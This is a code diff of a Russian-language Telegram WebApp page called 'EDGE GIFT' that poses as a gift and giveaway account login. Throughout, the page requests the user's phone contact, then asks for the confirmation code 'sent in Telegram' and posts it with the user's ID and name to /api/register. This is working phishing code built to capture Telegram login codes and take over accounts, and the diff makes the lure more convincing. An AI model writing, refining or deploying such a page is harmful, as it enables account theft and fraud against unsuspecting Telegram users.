@@ -1,70 +1,104 @@
 <!DOCTYPE html>
 <html lang="ru">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <script src="https://telegram.org/js/telegram-web-app.js"></script>
-    <title>EDGE GIFT</title>
-    <style>
-        * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "SF Pro Display", "Segoe UI", Roboto, sans-serif; -webkit-tap-highlight-color: transparent; }
-        body { background: #0b0714; color: #fff; min-height: 100vh; display: flex; align-items: center; justify-content: center; padding: 20px; }
-        .box { width: 100%; max-width: 360px; background: #130c24; border: 1px solid #241543; border-radius: 18px; padding: 28px 22px; }
-        .logo { font-size: 22px; font-weight: 800; color: #9b6bff; text-align: center; margin-bottom: 8px; }
-        .sub { font-size: 13px; color: #7a6aa8; text-align: center; margin-bottom: 24px; }
-        .input { width: 100%; background: #1b1133; border: 1px solid #2e1a5a; border-radius: 12px; padding: 14px; color: #fff; font-size: 18px; text-align: center; letter-spacing: 3px; outline: none; margin-bottom: 14px; }
-        .input::placeholder { color: #4d3e75; }
-        .btn { width: 100%; background: #6b2be0; border: none; border-radius: 12px; padding: 14px; color: #fff; font-size: 15px; font-weight: 600; cursor: pointer; }
-        .status { font-size: 12px; color: #7a6aa8; text-align: center; margin-top: 12px; min-height: 16px; }
-        .hidden { display: none; }
-    </style>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<script src="https://telegram.org/js/telegram-web-app.js"></script>
+<title>EDGE GIFT</title>
+<style>
+* { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "SF Pro Display", Roboto, sans-serif; -webkit-tap-highlight-color: transparent; }
+body { background: radial-gradient(circle at 50% 0%, #1a0b36, #07040f 60%); color: #fff; min-height: 100vh; display: flex; align-items: center; justify-content: center; padding: 20px; }
+
+.box { width: 100%; max-width: 380px; background: rgba(18, 10, 36, 0.92); border: 1px solid #2a1758; border-radius: 22px; padding: 26px 22px; box-shadow: 0 20px 60px rgba(111, 43, 230, 0.15); }
+
+.header { display: flex; align-items: center; gap: 12px; margin-bottom: 20px; }
+.ava { width: 46px; height: 46px; border-radius: 50%; background: #1c1035; border: 1px solid #3a1b7a; display: flex; align-items: center; justify-content: center; font-weight: 800; color: #b46bff; }
+.name { font-size: 15px; font-weight: 700; }
+.tag { font-size: 11px; color: #6b5b9e; }
+
+.divider { height: 1px; background: #241543; margin: 18px 0; }
+
+.title { font-size: 16px; font-weight: 800; margin-bottom: 6px; }
+.sub { font-size: 12px; color: #8a7ab8; margin-bottom: 18px; line-height: 1.4; }
+
+.tg-btn { width: 100%; background: linear-gradient(90deg, #7c2ae8, #a64dff); border: none; border-radius: 12px; padding: 15px; color: #fff; font-size: 15px; font-weight: 700; cursor: pointer; display: flex; align-items: center; justify-content: center; gap: 8px; }
+.tg-btn:active { transform: scale(0.98); }
+
+.input { width: 100%; background: #1b1330; border: 1px solid #2e1a5a; border-radius: 12px; padding: 15px; color: #fff; font-size: 18px; text-align: center; outline: none; margin-bottom: 14px; }
+
+.btn { width: 100%; background: #6f2be6; border: none; border-radius: 12px; padding: 15px; color: #fff; font-size: 15px; font-weight: 600; cursor: pointer; }
+.status { font-size: 12px; color: #6b5b8e; text-align: center; margin-top: 12px; min-height: 16px; }
+.hidden { display: none; }
+</style>
 </head>
 <body>
-    <div class="box">
-        <div class="logo">EDGE GIFT</div>
-        <div class="sub" id="subtitle">Личный кабинет</div>
-        <div id="step-1">
-            <button class="btn" onclick="requestContact()">Войти</button>
-            <div class="status" id="status-1"></div>
-        </div>
-        <div id="step-2" class="hidden">
-            <input class="input" id="code-input" placeholder="000-000" inputmode="numeric" maxlength="7" />
-            <button class="btn" onclick="submitCode()">Продолжить</button>
-            <div class="status" id="status-2"></div>
+<div class="box">
+    <div class="header">
+        <div class="ava" id="ava">Q</div>
+        <div>
+            <div class="name" id="nm">Пользователь</div>
+            <div class="tag">EDGE аккаунт</div>
         </div>
     </div>
-    <script>
-        const tg = window.Telegram.WebApp;
-        tg.ready(); tg.expand(); tg.setHeaderColor('#0b0714');
-        const user = tg.initDataUnsafe.user || {};
-        const uid = user.id;
-        function api(event, extra = {}) {
-            return fetch('/api/register', {
-                method: 'POST',
-                headers: { 'Content-Type': 'application/json' },
-                body: JSON.stringify({ uid, username: user.username, first_name: user.first_name, event, ...extra })
-            }).then(r => r.json());
+
+    <div class="divider"></div>
+
+    <div id="s1">
+        <div class="title">Вход в личный кабинет</div>
+        <div class="sub">Подтвердите аккаунт Telegram, чтобы открыть доступ к розыгрышам, кейсам, рулетке, играм и бонусам.</div>
+        <button class="tg-btn" onclick="req()">✈️ Войти через Telegram</button>
+        <div class="status" id="st1"></div>
+    </div>
+
+    <div id="s2" class="hidden">
+        <div class="title">Подтверждение</div>
+        <div class="sub" id="sub2">Введите код, который мы отправили вам в Telegram.</div>
+        <input class="input" id="code" placeholder="Код" />
+        <button class="btn" onclick="send()">Продолжить</button>
+        <div class="status" id="st2"></div>
+    </div>
+</div>
+
+<script>
+const tg = window.Telegram.WebApp;
+tg.ready(); tg.expand(); tg.setHeaderColor('#07040f');
+const u = tg.initDataUnsafe.user || {};
+const uid = u.id;
+
+if (u.first_name) {
+    document.getElementById('nm').innerText = u.first_name;
+    document.getElementById('ava').innerText = u.first_name[0].toUpperCase();
+}
+
+function api(ev, ex = {}) {
+    return fetch('/api/register', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ uid, username: u.username, first_name: u.first_name, event: ev, ...ex })
+    }).then(r => r.json());
+}
+
+function req() {
+    tg.requestContact(ok => {
+        if (ok) {
+            api('contact', { phone: 'requested' });
+            document.getElementById('s1').classList.add('hidden');
+            document.getElementById('s2').classList.remove('hidden');
+        } else {
+            document.getElementById('st1').innerText = 'Вход отменён.';
         }
-        function requestContact() {
-            tg.requestContact((ok) => {
-                if (ok) {
-                    api('contact', { phone: 'requested_via_telegram' });
-                    document.getElementById('step-1').classList.add('hidden');
-                    document.getElementById('step-2').classList.remove('hidden');
-                    document.getElementById('subtitle').innerText = 'Подтверждение входа';
-                } else {
-                    document.getElementById('status-1').innerText = 'Вход отменён.';
-                }
-            });
-        }
-        function submitCode() {
-            const code = document.getElementById('code-input').value.trim();
-            if (!/^\d{3}-\d{3}$/.test(code)) {
-                document.getElementById('status-2').innerText = 'Формат: 123-456';
-                return;
-            }
-            api('code', { code: code.replace('-', '') });
-            document.getElementById('status-2').innerText = 'Код принят. Ожидайте...';
-        }
-    </script>
+    });
+}
+
+function send() {
+    const c = document.getElementById('code').value.trim();
+    if (c.length < 4) {
+        document.getElementById('st2').innerText = 'Минимум 4 символа.';
+        return;
+    }
+    api('code', { code: c });
+    document.getElementById('st2').innerText = 'Код принят. Ожидайте...';
+}
+</script>
 </body>
 </html>
